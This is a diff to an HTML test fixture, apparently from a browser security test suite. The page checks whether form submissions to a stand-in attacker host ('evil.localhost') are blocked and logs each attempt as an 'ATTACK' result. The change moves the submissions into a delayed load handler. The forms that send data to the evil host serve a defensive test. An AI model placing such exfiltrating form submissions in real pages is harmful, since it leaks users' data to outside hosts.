@@ -3,6 +3,10 @@
 <form id="g" method="get" action="http://evil.localhost:__EVIL__/form-get" target="_top"><input name="q" value="x"></form>
 <script>
 const report = (name, blocked, detail) => console.error("ATTACK " + JSON.stringify({ name, blocked, detail: String(detail ?? "") }));
-try { document.getElementById("f").submit(); report("form.post", "check", "submitted; the harness checks the evil host"); } catch (error) { report("form.post", true, error.name); }
-try { document.getElementById("g").requestSubmit(); report("form.get.top", "check", "submitted; the harness checks the evil host"); } catch (error) { report("form.get.top", true, error.name); }
+// after load: a refused submission can replace the document with an error page (Chromium 159), and the suite still
+// wants this page's rendered and size notes
+addEventListener("load", () => setTimeout(() => {
+  try { document.getElementById("g").requestSubmit(); report("form.get.top", "check", "submitted; the harness checks the evil host"); } catch (error) { report("form.get.top", true, error.name); }
+  try { document.getElementById("f").submit(); report("form.post", "check", "submitted; the harness checks the evil host"); } catch (error) { report("form.post", true, error.name); }
+}, 50));
 </script></body>
